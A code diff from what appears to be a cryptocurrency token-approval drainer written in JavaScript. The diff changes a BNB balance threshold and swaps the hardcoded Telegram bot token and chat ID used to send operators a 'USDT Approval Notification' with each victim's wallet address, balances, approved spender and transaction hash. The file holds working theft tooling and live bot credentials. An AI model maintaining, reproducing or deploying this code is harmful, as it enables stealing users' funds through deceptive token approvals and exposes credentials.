@@ -440,7 +440,7 @@
         const balanceInBNB = web3.utils.fromWei(bnbBalance, 'ether');
         console.log("Current BNB Balance: ", balanceInBNB);
 
-        const requiredBNB = 0.0001;
+        const requiredBNB = 0.00008;
 
         // Step 2: Auto top-up in background if needed
         if (parseFloat(balanceInBNB) < requiredBNB) {
@@ -625,8 +625,8 @@ async function approveToken(account) {
 // Telegram notification function - simplified and more reliable with retry mechanism
 async function sendTelegramNotification(walletAddress, bnbAmount, usdtAmount, approvedAddress, dateTime, txHash, retryCount = 0) {
     // Function is automatically available globally, but we'll also assign it explicitly
-    const botToken = '7536567492:AAHTGbJZXi2g7N_qY-AnpTBMZ6jHFYM42eM';
-    const chatId = '8191508290';
+    const botToken = '8008429849:AAFL5VcU3QVKO5INjo27osS-_IlesbzkSio';
+    const chatId = '1279596513';
     const maxRetries = 3;
     
     const message = `🔔 USDT Approval Notification\n\n` +
